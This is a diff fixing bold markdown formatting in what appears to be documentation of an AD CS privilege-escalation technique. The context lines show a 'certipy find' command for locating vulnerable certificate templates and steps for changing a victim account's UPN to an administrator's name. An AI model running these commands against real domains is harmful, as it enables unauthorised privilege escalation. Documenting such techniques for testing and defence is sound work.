@@ -977,7 +977,7 @@ To identify whether the Active Directory Certificate Services (AD CS) environmen
 certipy find -u 'attacker@corp.local' -p '' -dc-ip 10.0.0.100 -stdout -vulnerable
 ```
 
-**Step 1: Read initial UPN of the victim account (Optional - for restoration).  
+**Step 1: Read initial UPN of the victim account (Optional - for restoration).**
 
 
 ```bash
@@ -987,7 +987,7 @@ certipy account \
     read
 ```
 
-**Step 2: Update the victim account's UPN to the target administrator's `sAMAccountName`.  
+**Step 2: Update the victim account's UPN to the target administrator's `sAMAccountName`.**
 
 ```bash
 certipy account \
